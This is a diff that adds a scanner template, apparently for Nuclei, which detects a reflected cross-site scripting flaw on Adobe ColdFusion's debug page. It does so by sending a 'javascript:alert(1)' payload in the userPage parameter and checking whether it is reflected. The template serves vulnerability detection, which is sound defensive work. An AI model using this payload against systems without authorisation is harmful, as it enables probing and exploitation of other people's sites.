@@ -1,0 +1,29 @@
+id: jaeles-coldfusion-debug-xss
+name: Adobe ColdFusion Debug Page XSS
+severity: medium
+tags:
+- common
+- xss
+- jaeles
+info:
+  imported-from: jaeles
+requests:
+- method: GET
+  path:
+  - '{{endpoint}}debug/cf_debugFr.cfm?userPage=javascript:alert(1)'
+  headers:
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:55.0) Gecko/20100101 Firefox/55
+  attack: batteringram
+  payloads:
+    endpoint:
+    - /CFIDE/
+    - /cfusion/
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    words:
+    - '"cf_main_cf" src="javascript:alert(1)"'
